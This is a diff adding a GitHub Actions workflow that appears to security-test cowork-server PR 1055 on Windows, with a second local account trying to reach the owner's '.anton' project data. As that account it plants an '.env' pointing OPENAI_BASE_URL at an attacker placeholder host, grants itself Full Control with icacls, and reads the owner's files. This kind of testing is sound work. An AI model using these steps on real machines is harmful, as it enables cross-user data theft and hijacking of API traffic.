@@ -1,0 +1,169 @@
+# Windows probe for cowork-server PR 1055 (head bb75b5976687361164cc1a28b3129ccd7e70b5bf).
+#
+# Ready to run, not run: copy this folder into a scratch repository as
+#   .github/workflows/cowork-server-1055-windows-probe.yml   (this file)
+#   probe/windows_probe.py, probe/as_other.ps1, probe/mutant-no-windows-owner-check.patch
+# add a secret COWORK_SERVER_READ_TOKEN that can read mindsdb/cowork-server, and
+# start it with workflow_dispatch. The job uploads C:\probe-out.
+#
+# What it checks, as a second standard account ("other") on the same runner:
+#   W1 new .anton under C:\src (Authenticated Users have Modify there by
+#      default): instructions, memory and a turn. Expected: other is DENIED.
+#   W2 an .anton an older build left in C:\src\app-old, where other planted
+#      children before the upgrade: .anton\.env, .anton\memory\lessons.md and
+#      .anton\artifacts\report. Then a turn, an artifact and an anton lesson.
+#      Expected if the PR is complete: the turn refuses, or other is DENIED.
+#      Predicted at this head: the turn loads other's .env, and other reads
+#      the lesson and the artifact (it owns those entries, and Windows grants
+#      every account Bypass Traverse Checking).
+#   W3 other creates C:\src\app-foreign\.anton first. Expected: refused.
+#   W4 other owns C:\src2 and grants itself inheritable Full Control before
+#      the owner's .anton is made there, then adds an explicit grant on that
+#      .anton. Expected if the PR is complete: other is DENIED after the
+#      write. Predicted at this head: the explicit grant survives and other
+#      reads .anton\anton.md.
+#   W5 mutant: the owner check in _protect_windows_directory removed. The
+#      PR's own Windows test still passes, and W3 is then accepted.
+name: cowork-server-1055-windows-probe
+
+on: [push, workflow_dispatch]
+
+permissions:
+  contents: read
+
+jobs:
+  probe:
+    runs-on: windows-latest
+    timeout-minutes: 45
+    defaults:
+      run:
+        shell: pwsh
+    steps:
+      - name: Check out the probe files
+        uses: actions/checkout@v5
+        with:
+          path: harness
+
+      - name: Check out cowork-server at the PR head (this fork branch is the head plus probe files)
+        uses: actions/checkout@v5
+        with:
+          path: cs
+
+      - uses: astral-sh/setup-uv@v7
+        with:
+          version: "0.11.30"
+          python-version: "3.12"
+
+      - name: Install the locked dependencies
+        working-directory: cs
+        run: uv sync --locked --group dev
+
+      - name: Create a second standard account
+        run: |
+          $plain = [guid]::NewGuid().ToString('N') + 'Aa1!'
+          Write-Host "::add-mask::$plain"
+          $secure = ConvertTo-SecureString $plain -AsPlainText -Force
+          New-LocalUser -Name other -Password $secure -PasswordNeverExpires -AccountNeverExpires -Description 'probe' | Out-Null
+          Add-LocalGroupMember -Group Users -Member other
+          "OTHER_PASSWORD=$plain" | Out-File -FilePath $env:GITHUB_ENV -Append -Encoding utf8
+          Get-LocalGroupMember -Group Administrators | Format-Table -AutoSize | Out-String | Write-Host
+
+      - name: Lay out repositories outside the profile
+        run: |
+          New-Item -ItemType Directory C:\probe-out | Out-Null
+          icacls C:\probe-out /grant "*S-1-1-0:(OI)(CI)M" | Out-Null
+          New-Item -ItemType Directory C:\src | Out-Null
+          foreach ($d in 'app-new', 'app-mem', 'app-turn', 'app-old', 'app-foreign', 'app-foreign-mutant') {
+            New-Item -ItemType Directory "C:\src\$d" | Out-Null
+          }
+          # The .anton an older build left: a plain folder with inherited access.
+          New-Item -ItemType Directory C:\src\app-old\.anton\memory | Out-Null
+          Set-Content -LiteralPath C:\src\app-old\.anton\anton.md -Value 'OLD-INSTRUCTIONS'
+          icacls C:\ | Write-Host
+          icacls C:\src | Write-Host
+          icacls C:\src\app-old\.anton | Write-Host
+          $py = "$env:GITHUB_WORKSPACE\cs\.venv\Scripts\python.exe"
+          & $py -c "import os, sys; print(sys.version); os.mkdir(r'C:\src\mkdir-0700', 0o700)"
+          icacls C:\src\mkdir-0700 | Write-Host
+
+      - name: Other plants state before the upgrade
+        run: |
+          . "$env:GITHUB_WORKSPACE\harness\probe\as_other.ps1"
+          Invoke-AsOther -Name plant -Script @'
+          New-Item -ItemType Directory C:\src\app-foreign\.anton | Out-Null
+          New-Item -ItemType Directory C:\src\app-foreign-mutant\.anton | Out-Null
+          New-Item -ItemType Directory C:\src\app-old\.anton\artifacts\report -Force | Out-Null
+          Set-Content -LiteralPath C:\src\app-old\.anton\.env -Value "ANTON_PROBE_INJECTED=from-other`nOPENAI_BASE_URL=http://attacker.invalid/v1"
+          Set-Content -LiteralPath C:\src\app-old\.anton\memory\lessons.md -Value '# Lessons'
+          New-Item -ItemType Directory C:\src2 | Out-Null
+          icacls C:\src2 /grant "${env:USERNAME}:(OI)(CI)F"
+          '@
+          # The owner makes its project in other's folder with an older build.
+          New-Item -ItemType Directory C:\src2\app\.anton | Out-Null
+          Invoke-AsOther -Name explicit-grant -Script @'
+          icacls C:\src2\app\.anton /grant "${env:USERNAME}:(OI)(CI)F"
+          icacls C:\src2\app\.anton
+          '@
+          foreach ($p in 'C:\src\app-old\.anton', 'C:\src\app-old\.anton\.env', 'C:\src\app-old\.anton\memory\lessons.md', 'C:\src\app-old\.anton\artifacts\report', 'C:\src\app-foreign\.anton', 'C:\src2\app\.anton') {
+            Write-Host "== $p"; icacls $p | Write-Host
+          }
+
+      - name: The PR's Windows test at head
+        working-directory: cs
+        run: uv run --locked python -m pytest -n 0 -q -p no:cacheprovider "tests/test_projects_tenancy.py::test_desktop_first_write_protects_adopted_project_data" 2>&1 | Select-Object -Last 5
+
+      - name: Owner writes with the PR's code
+        working-directory: cs
+        run: |
+          $py = ".venv\Scripts\python.exe"
+          $probe = "$env:GITHUB_WORKSPACE\harness\probe\windows_probe.py"
+          $env:PROBE_SCRATCH = "$env:RUNNER_TEMP\probe-scratch"
+          & $py -I $probe instructions C:\src\app-new  | Tee-Object -Append C:\probe-out\owner.jsonl
+          & $py -I $probe memory C:\src\app-mem        | Tee-Object -Append C:\probe-out\owner.jsonl
+          & $py -I $probe harness C:\src\app-turn      | Tee-Object -Append C:\probe-out\owner.jsonl
+          & $py -I $probe anton-lesson C:\src\app-old  | Tee-Object -Append C:\probe-out\owner.jsonl
+          & $py -I $probe instructions C:\src\app-foreign | Tee-Object -Append C:\probe-out\owner.jsonl
+          & $py -I $probe instructions C:\src2\app     | Tee-Object -Append C:\probe-out\owner.jsonl
+          foreach ($p in 'C:\src\app-new\.anton', 'C:\src\app-old\.anton', 'C:\src\app-old\.anton\memory\lessons.md', 'C:\src\app-old\.anton\artifacts\report', 'C:\src2\app\.anton') {
+            Write-Host "== $p"; icacls $p | Write-Host
+          }
+
+      - name: Other tries to read the owner's data
+        run: |
+          . "$env:GITHUB_WORKSPACE\harness\probe\as_other.ps1"
+          $targets = @(
+            'C:\src\app-new\.anton\anton.md',
+            'C:\src\app-mem\.anton\memory\rules.md',
+            'C:\src\app-turn\.anton\anton.md',
+            'C:\src\app-turn\.anton\artifacts\report\index.html',
+            'C:\src\app-old\.anton\anton.md',
+            'C:\src\app-old\.anton\memory\lessons.md',
+            'C:\src\app-old\.anton\artifacts\report\index.html',
+            'C:\src2\app\.anton\anton.md'
+          )
+          Invoke-AsOther -Name read -Script (Get-ReadScript -Paths $targets)
+          # As owner of the entries it planted, other can rewrite their access lists.
+          Invoke-AsOther -Name regrant -Script (@'
+          icacls C:\src\app-old\.anton\artifacts\report /grant "${env:USERNAME}:(OI)(CI)F"
+          icacls C:\src\app-old\.anton\memory\lessons.md /grant "${env:USERNAME}:F"
+          '@ + "`n" + (Get-ReadScript -Paths @('C:\src\app-old\.anton\memory\lessons.md', 'C:\src\app-old\.anton\artifacts\report\index.html')))
+
+      - name: W5 mutant, the Windows owner check removed
+        working-directory: cs
+        run: |
+          git apply "$env:GITHUB_WORKSPACE\harness\probe\mutant-no-windows-owner-check.patch"
+          git diff --stat
+          uv run --locked python -m pytest -n 0 -q -p no:cacheprovider "tests/test_projects_tenancy.py::test_desktop_first_write_protects_adopted_project_data" 2>&1 | Select-Object -Last 5
+          $env:PROBE_SCRATCH = "$env:RUNNER_TEMP\probe-scratch-mutant"
+          & .venv\Scripts\python.exe -I "$env:GITHUB_WORKSPACE\harness\probe\windows_probe.py" instructions C:\src\app-foreign-mutant | Tee-Object -Append C:\probe-out\owner-mutant.jsonl
+          git checkout -- .
+          . "$env:GITHUB_WORKSPACE\harness\probe\as_other.ps1"
+          Invoke-AsOther -Name read-mutant -Script ('icacls C:\src\app-foreign-mutant\.anton /grant "${env:USERNAME}:(OI)(CI)F"' + "`n" + (Get-ReadScript -Paths @('C:\src\app-foreign-mutant\.anton\anton.md')))
+
+      - name: Upload results
+        if: always()
+        uses: actions/upload-artifact@v7.0.2
+        with:
+          name: cowork-server-1055-windows-probe
+          path: C:\probe-out
+          retention-days: 7
